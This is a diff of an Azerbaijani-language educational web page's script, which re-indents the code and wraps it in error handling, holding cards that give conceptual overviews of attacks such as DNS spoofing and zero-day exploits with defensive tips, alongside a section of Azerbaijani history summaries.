-                shortDesc: 'Domen adının IP qarşılığını dəyişdirərək istifadəçini saxta ünvana yönləndirmək.',
-                fullSummary: 'DNS cavablarını manipulyasiya edərək istifadəçini fərqli serverə aparan hücum üsuludur.',
-                steps: [
-                    'Şəbəkə və ya DNS sorğularına müdaxilə edilir.',
-                    'Sayt adına qarşı saxta IP ünvanı qaytarılır.',
-                    'Brauzer saxta serverə qoşulur.',
-                    'İstifadəçi fərqli səhifə ilə qarşılaşır.'
-                ],
-                codeExample: `Normal: sayt.az -> 185.12.45.10\nSaxta:  sayt.az -> 94.20.112.88`,
-                defenses: [
-                    'DNS-over-HTTPS (DoH) aktiv edin.',
-                    'Router-in admin şifrəsini güclü şifrə ilə dəyişin.',
-                    'Etibarlı DNS serverlərdən istifadə edin.'
-                ]
-            },
-            {
-                id: 'zeroday',
-                category: 'veb',
-                categoryLabel: 'Sistem Boşluqları',
-                risk: 'Kritik',
-                icon: 'bug',
-                title: 'Zero-Day (Sıfırıncı Gün) Hücumları',
-                shortDesc: 'Hələ yeniləməsi çıxmamış və istehsalçının yeni aşkarladığı boşluqlardan istifadə.',
-                fullSummary: 'Rəsmi təhlükəsizlik yaması yayımlanmamış boşluqların istismarıdır.',
-                steps: [
-                    'Proqramda gizli boşluq aşkarlanır.',
-                    'Rəsmi yeniləmə olmadığından boşluq açıq qalır.',
-                    'Boşluğu işə salan kod hazırlanır.',
-                    'Sistem yeniləndikdən sonra boşluq bağlanır.'
-                ],
-                codeExample: `[Boşluq aşkarlanır] -> [İstismar cəhdi] -> [Yeniləmə çıxır və boşluq bağlanır]`,
-                defenses: [
-                    'Avtomatik yeniləmələri aktiv saxlayın.',
-                    'Yalnız rəsmi mənbələrdən tətbiq yükləyin.',
-                    'Müasir təhlükəsizlik həllərindən istifadə edin.'
-                ]
-            }
-        ];
-
-        const gridEl = document.getElementById('hackCardsGrid');
-
-        function renderCards(filter = 'all') {
-            gridEl.innerHTML = '';
-            const filtered = filter === 'all' 
-                ? hackTechniques 
-                : hackTechniques.filter(item => item.category === filter);
-
-            filtered.forEach(item => {
-                const card = document.createElement('div');
-                card.className = 'flex flex-col justify-between p-6 rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-800 hover:border-emerald-500/60 shadow-sm hover:shadow-xl hover:shadow-emerald-500/5 transition-all duration-300 group';
-                
-                card.innerHTML = `
-                    <div>
-                        <div class="flex items-center justify-between mb-4">
-                            <div class="w-12 h-12 rounded-xl bg-emerald-500/10 text-emerald-600 dark:text-emerald-400 flex items-center justify-center group-hover:scale-110 transition-transform">
-                                <i data-lucide="${item.icon}" class="w-6 h-6"></i>
-                            </div>
-                            <span class="text-xs font-mono px-2.5 py-1 rounded-md bg-slate-100 dark:bg-slate-800 text-slate-600 dark:text-slate-300">
-                                ${item.categoryLabel}
-                            </span>
-                        </div>
-                        <h3 class="text-xl font-bold mb-2.5 group-hover:text-emerald-500 transition-colors">
-                            ${item.title}
-                        </h3>
-                        <p class="text-sm text-slate-600 dark:text-slate-400 leading-relaxed mb-6">
-                            ${item.shortDesc}
-                        </p>
-                    </div>
-                    <div class="pt-4 border-t border-slate-100 dark:border-slate-800/80 flex items-center justify-between">
-                        <span class="text-xs font-semibold text-red-500">Risk: ${item.risk}</span>
-                        <button onclick="openHackModal('${item.id}')" class="inline-flex items-center gap-1.5 px-4 py-2 rounded-xl bg-emerald-600/10 hover:bg-emerald-600 text-emerald-600 dark:text-emerald-400 hover:text-white font-semibold text-xs sm:text-sm transition-all">
-                            <span>Necə Edilir? (Ətraflı Aç)</span>
-                            <i data-lucide="arrow-up-right" class="w-4 h-4"></i>
-                        </button>
-                    </div>
-                `;
-                gridEl.appendChild(card);
-            });
-
-            lucide.createIcons();
-        }
-
-        function filterCards(category) {
-            document.querySelectorAll('.filter-btn').forEach(btn => {
-                if (btn.dataset.filter === category) {
-                    btn.classList.remove('bg-slate-200', 'dark:bg-slate-800');
-                    btn.classList.add('bg-emerald-600', 'text-white');
-                } else {
-                    btn.classList.add('bg-slate-200', 'dark:bg-slate-800');
-                    btn.classList.remove('bg-emerald-600', 'text-white');
+                    defenses: [
+                        'Password Manager istifadə edin.',
+                        'Ekran klaviaturasından yararlanın.',
+                        'Antivirus və sistem yoxlamaları aparın.'
+                    ]
+                },
+                {
+                    id: 'dnsspoofing',
+                    category: 'sebeke',
+                    categoryLabel: 'Şəbəkə Hücumları',
+                    risk: 'Yüksək',
+                    icon: 'globe-lock',
+                    title: 'DNS Spoofing (DNS Zəhərlənməsi)',
+                    shortDesc: 'Domen adının IP qarşılığını dəyişdirərək istifadəçini saxta ünvana yönləndirmək.',
+                    fullSummary: 'DNS cavablarını manipulyasiya edərək istifadəçini fərqli serverə aparan hücum üsuludur.',
+                    steps: [
+                        'Şəbəkə və ya DNS sorğularına müdaxilə edilir.',
+                        'Sayt adına qarşı saxta IP ünvanı qaytarılır.',
+                        'Brauzer saxta serverə qoşulur.',
+                        'İstifadəçi fərqli səhifə ilə qarşılaşır.'
+                    ],
+                    codeExample: `Normal: sayt.az -> 185.12.45.10\nSaxta:  sayt.az -> 94.20.112.88`,
+                    defenses: [
+                        'DNS-over-HTTPS (DoH) aktiv edin.',
+                        'Router-in admin şifrəsini güclü şifrə ilə dəyişin.',
+                        'Etibarlı DNS serverlərdən istifadə edin.'
+                    ]
+                },
+                {
+                    id: 'zeroday',
+                    category: 'veb',
+                    categoryLabel: 'Sistem Boşluqları',
+                    risk: 'Kritik',
+                    icon: 'bug',
+                    title: 'Zero-Day (Sıfırıncı Gün) Hücumları',
+                    shortDesc: 'Hələ yeniləməsi çıxmamış və istehsalçının yeni aşkarladığı boşluqlardan istifadə.',
+                    fullSummary: 'Rəsmi təhlükəsizlik yaması yayımlanmamış boşluqların istismarıdır.',
+                    steps: [
+                        'Proqramda gizli boşluq aşkarlanır.',
+                        'Rəsmi yeniləmə olmadığından boşluq açıq qalır.',
+                        'Boşluğu işə salan kod hazırlanır.',
+                        'Sistem yeniləndikdən sonra boşluq bağlanır.'
+                    ],
+                    codeExample: `[Boşluq aşkarlanır] -> [İstismar cəhdi] -> [Yeniləmə çıxır və boşluq bağlanır]`,
+                    defenses: [
+                        'Avtomatik yeniləmələri aktiv saxlayın.',
+                        'Yalnız rəsmi mənbələrdən tətbiq yükləyin.',
+                        'Müasir təhlükəsizlik həllərindən istifadə edin.'
+                    ]
                 }
-            });
-            renderCards(category);
-        }
+            ];
 
-        const modalEl = document.getElementById('hackDetailModal');
+            const gridEl = document.getElementById('hackCardsGrid');
 
-        function openHackModal(id) {
-            const item = hackTechniques.find(h => h.id === id);
-            if (!item) return;
+            function renderCards(filter = 'all') {
+                gridEl.innerHTML = '';
+                const filtered = filter === 'all' 
+                    ? hackTechniques 
+                    : hackTechniques.filter(item => item.category === filter);
 
-            document.getElementById('modalBadge').textContent = item.categoryLabel;
-            document.getElementById('modalRisk').textContent = 'Təhlükə səviyyəsi: ' + item.risk;
-            document.getElementById('modalTitle').textContent = item.title;
-            document.getElementById('modalSummary').textContent = item.fullSummary;
-            document.getElementById('modalCode').textContent = item.codeExample;
+                filtered.forEach(item => {
+                    const card = document.createElement('div');
+                    card.className = 'flex flex-col justify-between p-6 rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-800 hover:border-emerald-500/60 shadow-sm hover:shadow-xl hover:shadow-emerald-500/5 transition-all duration-300 group';
+                    
+                    card.innerHTML = `
+                        <div>
+                            <div class="flex items-center justify-between mb-4">
+                                <div class="w-12 h-12 rounded-xl bg-emerald-500/10 text-emerald-600 dark:text-emerald-400 flex items-center justify-center group-hover:scale-110 transition-transform">
+                                    <i data-lucide="${item.icon}" class="w-6 h-6"></i>
+                                </div>
+                                <span class="text-xs font-mono px-2.5 py-1 rounded-md bg-slate-100 dark:bg-slate-800 text-slate-600 dark:text-slate-300">
+                                    ${item.categoryLabel}
+                                </span>
+                            </div>
+                            <h3 class="text-xl font-bold mb-2.5 group-hover:text-emerald-500 transition-colors">
+                                ${item.title}
+                            </h3>
+                            <p class="text-sm text-slate-600 dark:text-slate-400 leading-relaxed mb-6">
+                                ${item.shortDesc}
+                            </p>
+                        </div>
+                        <div class="pt-4 border-t border-slate-100 dark:border-slate-800/80 flex items-center justify-between">
+                            <span class="text-xs font-semibold text-red-500">Risk: ${item.risk}</span>
+                            <button onclick="openHackModal('${item.id}')" class="inline-flex items-center gap-1.5 px-4 py-2 rounded-xl bg-emerald-600/10 hover:bg-emerald-600 text-emerald-600 dark:text-emerald-400 hover:text-white font-semibold text-xs sm:text-sm transition-all">
+                                <span>Necə Edilir? (Ətraflı Aç)</span>
+                                <i data-lucide="arrow-up-right" class="w-4 h-4"></i>
+                            </button>
+                        </div>
+                    `;
+                    gridEl.appendChild(card);
+                });
 
-            const stepsEl = document.getElementById('modalSteps');
-            stepsEl.innerHTML = item.steps.map(step => `<li>${step}</li>`).join('');
-
-            const defenseEl = document.getElementById('modalDefense');
-            defenseEl.innerHTML = item.defenses.map(def => `<li>${def}</li>`).join('');
-
-            modalEl.classList.remove('hidden');
-            modalEl.classList.add('flex');
-            document.body.style.overflow = 'hidden';
-            lucide.createIcons();
-        }
-
-        function closeHackModal() {
-            modalEl.classList.add('hidden');
-            modalEl.classList.remove('flex');
-            document.body.style.overflow = '';
-        }
-
-        const disclaimerModal = document.getElementById('disclaimerModal');
-        function openDisclaimerModal() {
-            disclaimerModal.classList.remove('hidden');
-            disclaimerModal.classList.add('flex');
-        }
-        function closeDisclaimerModal() {
-            disclaimerModal.classList.add('hidden');
-            disclaimerModal.classList.remove('flex');
-        }
-
-        const historyDetails = {
-            qedim: {
-                period: 'E.ə. IX əsr — Eramızın VIII əsri',
-                capitals: 'Paytaxtlar: İzirtu, Qazaka, Qəbələ, Bərdə',
-                title: 'Qədim Azərbaycan Dövlətləri: Manna, Atropatena və Qafqaz Albaniyası',
-                intro: 'Azərbaycan dünyanın ən qədim sivilizasiya və dövlətçilik mərkəzlərindən biridir. Xalqımızın ulu əcdadları minilliklər əvvəl mərkəzləşdirilmiş dövlətlər qurmuş və müstəqillik mübarizəsi aparmışlar.',
-                facts: [
-                    '<strong>Manna Dövləti (E.ə. IX–VI əsrlər):</strong> Azərbaycan ərazisində yaranmış ilk mərkəzləşdirilmiş dövlətlərdəndir; paytaxtı İzirtu olmuşdur.',
-                    '<strong>Atropatena Dövləti (E.ə. IV əsr):</strong> Sərkərdə Atropat tərəfindən yaradılmışdır; Azərbaycan adı bu dövlətin adından formalaşmışdır.',
-                    '<strong>Qafqaz Albaniyası (E.ə. IV əsr — Eramızın VIII əsri):</strong> Öz əlifbasına, zəngin şəhər mədəniyyətinə və güclü idarəçiliyə malik qədim dövlət olmuşdur.'
-                ],
-                legacy: 'Bu dövlətlər Azərbaycan xalqının dövlətçilik ənənələrinin və mədəni kimliyinin əsasını qoymuşdur.'
-            },
-            orta: {
-                period: 'IX əsr — XVIII əsr',
-                capitals: 'Paytaxtlar: Şamaxı, Bakı, Gəncə, Təbriz, Ərdəbil',
-                title: 'Orta Əsrlər Dövlətçiliyi: Şirvanşahlar, Atabəylər və Səfəvilər İmperiyası',
-                intro: 'Orta əsrlərdə Azərbaycan həm siyasi qüdrəti, həm də elm, ədəbiyyat və memarlıq irsi ilə seçilmişdir.',
-                facts: [
-                    '<strong>Şirvanşahlar Dövləti:</strong> Uzunömürlü dövlət qurumlarından biri olmuş, memarlıq və idarəçilik ənənələrini inkişaf etdirmişdir.',
-                    '<strong>Azərbaycan Atabəyləri (Eldənizlər):</strong> Regionda mühüm siyasi gücə çevrilmiş və mədəniyyətin inkişafına dəstək vermişdir.',
-                    '<strong>Səfəvilər İmperiyası:</strong> Azərbaycan torpaqlarının böyük hissəsini vahid dövlət halında birləşdirmiş və Azərbaycan dilinin dövlət işlərində rolunu gücləndirmişdir.'
-                ],
-                legacy: 'Orta əsrlər dövlətləri milli dilimizin, memarlığımızın və dövlətçilik tariximizin parlaq səhifələrini yaratmışdır.'
-            },
-            axc: {
-                period: '28 May 1918 — 28 Aprel 1920',
-                capitals: 'Paytaxtlar: Gəncə (müvəqqəti), Bakı',
-                title: 'Azərbaycan Xalq Cümhuriyyəti — Şərqin İlk Demokratik Respublikası',
-                intro: '1918-ci il mayın 28-də İstiqlal Bəyannaməsinin qəbul edilməsi ilə müsəlman Şərqində ilk parlamentli respublika yaradıldı.',
-                facts: [
-                    '<strong>Bərabər Hüquqlar:</strong> Bütün vətəndaşlara bərabər hüquqlar verilmiş, qadınlara seçki hüququ tanınmışdır.',
-                    '<strong>Dövlət Rəmzləri və Ordu:</strong> Üçrəngli bayraq qəbul edilmiş, milli ordu quruculuğu həyata keçirilmişdir.',
-                    '<strong>Təhsil və Beynəlxalq Əlaqələr:</strong> Bakı Dövlət Universiteti təsis edilmiş, gənclər xaricə təhsil almağa göndərilmişdir.'
-                ],
-                legacy: 'AXC müstəqil dövlətçilik ideyasını yaşadaraq 1991-ci ildə bərpa edilən müstəqilliyimizin mənəvi dayağı olmuşdur.'
-            },
-            zefer: {
-                period: '18 Oktyabr 1991 — Günümüzədək',
-                capitals: 'Paytaxt: Bakı | Mədəniyyət Paytaxtı: Şuşa',
-                title: 'Dövlət Müstəqilliyinin Bərpası və 44 Günlük Şanlı Zəfər Tarixi',
-                intro: '1991-ci ildə dövlət müstəqilliyi bərpa edildikdən sonra Azərbaycan inkişaf və suverenliyini tam bərpa etmə yolunda mühüm mərhələlərdən keçmişdir.',
-                facts: [
-                    '<strong>Müstəqilliyin Möhkəmləndirilməsi:</strong> Dövlət institutları gücləndirilmiş və iqtisadi inkişaf strategiyaları həyata keçirilmişdir.',
-                    '<strong>44 Günlük Vətən Müharibəsi (2020):</strong> İşğal altında olan torpaqlarımız azad edilmiş, 8 Noyabr Zəfər Günü kimi tarixə düşmüşdür.',
-                    '<strong>Suverenliyin Tam Bərpası (2023):</strong> Azərbaycanın bütün ərazilərində qanunun aliliyi və dövlət suverenliyi tam bərpa olunmuşdur.'
-                ],
-                legacy: 'Müasir Azərbaycan suveren, güclü və inkişaf edən dövlət kimi gələcəyə doğru irəliləyir.'
+                lucide.createIcons();
             }
-        };
 
-        const historyModal = document.getElementById('historyDetailModal');
+            function filterCards(category) {
+                document.querySelectorAll('.filter-btn').forEach(btn => {
+                    if (btn.dataset.filter === category) {
+                        btn.classList.remove('bg-slate-200', 'dark:bg-slate-800');
+                        btn.classList.add('bg-emerald-600', 'text-white');
+                    } else {
+                        btn.classList.add('bg-slate-200', 'dark:bg-slate-800');
+                        btn.classList.remove('bg-emerald-600', 'text-white');
+                    }
+                });
+                renderCards(category);
+            }
 
-        function openHistoryModal(key) {
-            const data = historyDetails[key];
-            if (!data) return;
+            const modalEl = document.getElementById('hackDetailModal');
 
-            document.getElementById('histPeriodBadge').textContent = data.period;
-            document.getElementById('histCapitalBadge').textContent = data.capitals;
-            document.getElementById('histTitle').textContent = data.title;
-            document.getElementById('histIntro').textContent = data.intro;
-            document.getElementById('histLegacy').textContent = data.legacy;
+            function openHackModal(id) {
+                const item = hackTechniques.find(h => h.id === id);
+                if (!item) return;
 
-            const factsEl = document.getElementById('histFacts');
-            factsEl.innerHTML = data.facts.map(fact => `<li class="flex items-start gap-2.5"><span class="w-2 h-2 rounded-full bg-sky-500 mt-2 shrink-0"></span><span>${fact}</span></li>`).join('');
+                document.getElementById('modalBadge').textContent = item.categoryLabel;
+                document.getElementById('modalRisk').textContent = 'Təhlükə səviyyəsi: ' + item.risk;
+                document.getElementById('modalTitle').textContent = item.title;
+                document.getElementById('modalSummary').textContent = item.fullSummary;
+                document.getElementById('modalCode').textContent = item.codeExample;
 
-            historyModal.classList.remove('hidden');
-            historyModal.classList.add('flex');
-            document.body.style.overflow = 'hidden';
-            lucide.createIcons();
+                const stepsEl = document.getElementById('modalSteps');
+                stepsEl.innerHTML = item.steps.map(step => `<li>${step}</li>`).join('');
+
+                const defenseEl = document.getElementById('modalDefense');
+                defenseEl.innerHTML = item.defenses.map(def => `<li>${def}</li>`).join('');
+
+                modalEl.classList.remove('hidden');
+                modalEl.classList.add('flex');
+                document.body.style.overflow = 'hidden';
+                lucide.createIcons();
+            }
+
+            function closeHackModal() {
+                modalEl.classList.add('hidden');
+                modalEl.classList.remove('flex');
+                document.body.style.overflow = '';
+            }
+
+            const disclaimerModal = document.getElementById('disclaimerModal');
+            function openDisclaimerModal() {
+                disclaimerModal.classList.remove('hidden');
+                disclaimerModal.classList.add('flex');
+            }
+            function closeDisclaimerModal() {
+                disclaimerModal.classList.add('hidden');
+                disclaimerModal.classList.remove('flex');
+            }
+
+            const historyDetails = {
+                qedim: {
+                    period: 'E.ə. IX əsr — Eramızın VIII əsri',
+                    capitals: 'Paytaxtlar: İzirtu, Qazaka, Qəbələ, Bərdə',
+                    title: 'Qədim Azərbaycan Dövlətləri: Manna, Atropatena və Qafqaz Albaniyası',
+                    intro: 'Azərbaycan dünyanın ən qədim sivilizasiya və dövlətçilik mərkəzlərindən biridir. Xalqımızın ulu əcdadları minilliklər əvvəl mərkəzləşdirilmiş dövlətlər qurmuş və müstəqillik mübarizəsi aparmışlar.',
+                    facts: [
+                        '<strong>Manna Dövləti (E.ə. IX–VI əsrlər):</strong> Azərbaycan ərazisində yaranmış ilk mərkəzləşdirilmiş dövlətlərdəndir; paytaxtı İzirtu olmuşdur.',
+                        '<strong>Atropatena Dövləti (E.ə. IV əsr):</strong> Sərkərdə Atropat tərəfindən yaradılmışdır; Azərbaycan adı bu dövlətin adından formalaşmışdır.',
+                        '<strong>Qafqaz Albaniyası (E.ə. IV əsr — Eramızın VIII əsri):</strong> Öz əlifbasına, zəngin şəhər mədəniyyətinə və güclü idarəçiliyə malik qədim dövlət olmuşdur.'
+                    ],
+                    legacy: 'Bu dövlətlər Azərbaycan xalqının dövlətçilik ənənələrinin və mədəni kimliyinin əsasını qoymuşdur.'
+                },
+                orta: {
+                    period: 'IX əsr — XVIII əsr',
+                    capitals: 'Paytaxtlar: Şamaxı, Bakı, Gəncə, Təbriz, Ərdəbil',
+                    title: 'Orta Əsrlər Dövlətçiliyi: Şirvanşahlar, Atabəylər və Səfəvilər İmperiyası',
+                    intro: 'Orta əsrlərdə Azərbaycan həm siyasi qüdrəti, həm də elm, ədəbiyyat və memarlıq irsi ilə seçilmişdir.',
+                    facts: [
+                        '<strong>Şirvanşahlar Dövləti:</strong> Uzunömürlü dövlət qurumlarından biri olmuş, memarlıq və idarəçilik ənənələrini inkişaf etdirmişdir.',
+                        '<strong>Azərbaycan Atabəyləri (Eldənizlər):</strong> Regionda mühüm siyasi gücə çevrilmiş və mədəniyyətin inkişafına dəstək vermişdir.',
+                        '<strong>Səfəvilər İmperiyası:</strong> Azərbaycan torpaqlarının böyük hissəsini vahid dövlət halında birləşdirmiş və Azərbaycan dilinin dövlət işlərində rolunu gücləndirmişdir.'
+                    ],
+                    legacy: 'Orta əsrlər dövlətləri milli dilimizin, memarlığımızın və dövlətçilik tariximizin parlaq səhifələrini yaratmışdır.'
+                },
+                axc: {
+                    period: '28 May 1918 — 28 Aprel 1920',
+                    capitals: 'Paytaxtlar: Gəncə (müvəqqəti), Bakı',
+                    title: 'Azərbaycan Xalq Cümhuriyyəti — Şərqin İlk Demokratik Respublikası',
+                    intro: '1918-ci il mayın 28-də İstiqlal Bəyannaməsinin qəbul edilməsi ilə müsəlman Şərqində ilk parlamentli respublika yaradıldı.',
+                    facts: [
+                        '<strong>Bərabər Hüquqlar:</strong> Bütün vətəndaşlara bərabər hüquqlar verilmiş, qadınlara seçki hüququ tanınmışdır.',
+                        '<strong>Dövlət Rəmzləri və Ordu:</strong> Üçrəngli bayraq qəbul edilmiş, milli ordu quruculuğu həyata keçirilmişdir.',
+                        '<strong>Təhsil və Beynəlxalq Əlaqələr:</strong> Bakı Dövlət Universiteti təsis edilmiş, gənclər xaricə təhsil almağa göndərilmişdir.'
+                    ],
+                    legacy: 'AXC müstəqil dövlətçilik ideyasını yaşadaraq 1991-ci ildə bərpa edilən müstəqilliyimizin mənəvi dayağı olmuşdur.'
+                },
+                zefer: {
+                    period: '18 Oktyabr 1991 — Günümüzədək',
+                    capitals: 'Paytaxt: Bakı | Mədəniyyət Paytaxtı: Şuşa',
+                    title: 'Dövlət Müstəqilliyinin Bərpası və 44 Günlük Şanlı Zəfər Tarixi',
+                    intro: '1991-ci ildə dövlət müstəqilliyi bərpa edildikdən sonra Azərbaycan inkişaf və suverenliyini tam bərpa etmə yolunda mühüm mərhələlərdən keçmişdir.',
+                    facts: [
+                        '<strong>Müstəqilliyin Möhkəmləndirilməsi:</strong> Dövlət institutları gücləndirilmiş və iqtisadi inkişaf strategiyaları həyata keçirilmişdir.',
+                        '<strong>44 Günlük Vətən Müharibəsi (2020):</strong> İşğal altında olan torpaqlarımız azad edilmiş, 8 Noyabr Zəfər Günü kimi tarixə düşmüşdür.',
+                        '<strong>Suverenliyin Tam Bərpası (2023):</strong> Azərbaycanın bütün ərazilərində qanunun aliliyi və dövlət suverenliyi tam bərpa olunmuşdur.'
+                    ],
+                    legacy: 'Müasir Azərbaycan suveren, güclü və inkişaf edən dövlət kimi gələcəyə doğru irəliləyir.'
+                }
+            };
+
+            const historyModal = document.getElementById('historyDetailModal');
+
+            function openHistoryModal(key) {
+                const data = historyDetails[key];
+                if (!data) return;
+
+                document.getElementById('histPeriodBadge').textContent = data.period;
+                document.getElementById('histCapitalBadge').textContent = data.capitals;
+                document.getElementById('histTitle').textContent = data.title;
+                document.getElementById('histIntro').textContent = data.intro;
+                document.getElementById('histLegacy').textContent = data.legacy;
+
+                const factsEl = document.getElementById('histFacts');
+                factsEl.innerHTML = data.facts.map(fact => `<li class="flex items-start gap-2.5"><span class="w-2 h-2 rounded-full bg-sky-500 mt-2 shrink-0"></span><span>${fact}</span></li>`).join('');
+
+                historyModal.classList.remove('hidden');
+                historyModal.classList.add('flex');
+                document.body.style.overflow = 'hidden';
+                lucide.createIcons();
+            }
+
+            function closeHistoryModal() {
+                historyModal.classList.add('hidden');
+                historyModal.classList.remove('flex');
+                document.body.style.overflow = '';
+            }
+
+            modalEl.addEventListener('click', (e) => {
+                if (e.target === modalEl) closeHackModal();
+            });
+            disclaimerModal.addEventListener('click', (e) => {
+                if (e.target === disclaimerModal) closeDisclaimerModal();
+            });
+            historyModal.addEventListener('click', (e) => {
+                if (e.target === historyModal) closeHistoryModal();
+            });
+
+            renderCards('all');
+        } catch (err) {
+            console.error('KiberAz skript xətası:', err);
         }
-
-        function closeHistoryModal() {
-            historyModal.classList.add('hidden');
-            historyModal.classList.remove('flex');
-            document.body.style.overflow = '';
-        }
-
-        modalEl.addEventListener('click', (e) => {
-            if (e.target === modalEl) closeHackModal();
-        });
-        disclaimerModal.addEventListener('click', (e) => {
-            if (e.target === disclaimerModal) closeDisclaimerModal();
-        });
-        historyModal.addEventListener('click', (e) => {
-            if (e.target === historyModal) closeHistoryModal();
-        });
-
-        renderCards('all');
     </script>
 </body>
 </html>
